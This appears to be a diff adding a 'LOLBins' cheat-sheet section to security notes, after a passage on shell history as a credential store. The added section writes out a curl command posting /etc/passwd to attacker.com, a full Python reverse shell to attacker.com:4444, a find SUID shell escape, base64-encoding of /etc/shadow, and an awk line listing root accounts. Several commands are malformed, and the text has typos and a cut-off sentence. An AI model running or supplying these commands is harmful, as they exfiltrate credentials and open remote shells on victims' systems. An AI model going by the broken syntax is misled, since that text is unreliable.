@@ -516,3 +516,39 @@ What the Output Reveals to an Attacker:
 Shell history is an unintentional credential store. Passwords passed as command-line arguments (mysql -u root -pSecret123), curl commands with API tokens, scp commands revealing other hosts and usernames, and sudo commands showing what the user has escalated to before — all of this persists in plaintext in the history file. It is one of the highest-yield single files on a Linux system for an attacker who has just gained access.
 
 MITRE ATT&CK: T1552.003 — Unsecured Credentials: Bash History
+
+
+# LOLBins
+
+## curl - Data exfiltration
+
+`curl -X POST -d @/etc/passwd http://attacker.com/collect`
+
+Purpose: This transfers files off a target system used by developers and system administrators everyday. Defenders rarely alert it. An attacker can use it to exfiltrate 
+
+## `python3` = Reverse Shell
+
+`python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("attacker.com",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh"])'`
+
+Purpose: Spawns a fully interactive reverse shell using Python, which is installed by default on every Linux system.
+
+## `find` = SUID Privilege Escalation
+
+` find . -exec /bin/sh -p; quit`
+
+Purpose: Abuses the -exec flag of find to spawn a shell, eplouting the fact that find is commonly granted SUID or sudo permissions
+
+## `base64` - Payload Obfuscation
+
+`base64 /etc/shadow > /tmp.shadow.b64`
+
+`base64 -d shadow.b64`
+
+Purpose: This encodes sensititve file contents or malicious payloads in Base64, it bypasses and log monitoring that looks for known string.
+
+## `awk -F '$3  == 0 {print $1)' /etc/passwd`
+
+Purpose: This uses awwk to parse structed files and etract high valud data, with this case, all accounts with UID 0.
+
+
+
